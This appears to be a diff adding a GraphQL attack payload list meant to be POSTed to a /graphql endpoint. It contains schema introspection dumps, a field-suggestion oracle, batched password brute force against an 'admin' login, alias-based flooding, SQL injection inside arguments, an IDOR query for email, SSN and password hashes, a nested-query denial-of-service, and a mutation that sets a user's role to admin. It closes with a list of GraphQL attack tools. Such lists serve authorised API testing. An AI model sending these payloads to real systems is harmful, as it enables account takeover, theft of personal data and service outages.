@@ -1,0 +1,22 @@
+# GraphQL — introspection, injection, batching & abuse. Send to /graphql (POST JSON).
+# --- Introspection: dump the entire schema (often left enabled) ---
+{"query":"{__schema{types{name,fields{name,args{name,type{name}}}}}}"}
+{"query":"query{__schema{queryType{name}mutationType{name}types{name kind}}}"}
+# Single type introspection when full introspection is blocked
+{"query":"{__type(name:\"User\"){name,fields{name,type{name,kind}}}}"}
+# --- Field suggestion / typo oracle (works even with introspection off) ---
+{"query":"{usr}"}
+# --- Batching: brute force / rate-limit bypass via array of queries ---
+[{"query":"mutation{login(user:\"admin\",pass:\"a\"){token}}"},{"query":"mutation{login(user:\"admin\",pass:\"b\"){token}}"}]
+# --- Aliases: many operations in ONE request (brute force / DoS) ---
+{"query":"{a:user(id:1){name} b:user(id:2){name} c:user(id:3){name}}"}
+# --- SQLi / injection inside a GraphQL argument ---
+{"query":"{user(id:\"1 OR 1=1\"){name}}"}
+{"query":"{search(term:\"'\"){id}}"}
+# --- IDOR via object id argument ---
+{"query":"{user(id:2){email,ssn,passwordHash}}"}
+# --- Deeply nested query = resource exhaustion (DoS) ---
+{"query":"{a{b{c{d{e{f{g{h{id}}}}}}}}}"}
+# --- Mutation abuse: set fields you should not control ---
+{"query":"mutation{updateUser(id:1,role:\"admin\"){id,role}}"}
+# Tools: graphw00f (fingerprint), clairvoyance (rebuild schema), InQL, graphql-cop
